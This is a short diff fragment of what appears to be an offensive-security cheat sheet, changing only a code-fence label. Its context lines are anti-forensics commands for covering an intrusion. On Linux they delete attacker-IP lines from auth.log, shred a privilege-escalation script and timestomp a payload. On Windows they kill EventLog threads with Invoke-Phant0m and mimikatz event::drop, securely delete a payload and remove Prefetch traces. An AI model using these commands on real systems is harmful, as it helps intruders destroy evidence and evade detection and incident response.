@@ -91,7 +91,7 @@ sed -i '/<ATTACKER_IP>/d' /var/log/auth.log
 shred -zvu /tmp/linpeas.sh ; touch -r /bin/ls /tmp/payload.elf
 ```
 
-```
+```text
 :: Windows — surgical, not "wevtutil cl"
 Invoke-Phant0m   (kill EventLog threads)   |  mimikatz event::drop
 sdelete64.exe -z -s -q C:\Temp\payload.exe ; del /q /f C:\Windows\Prefetch\PAYLOAD*.pf
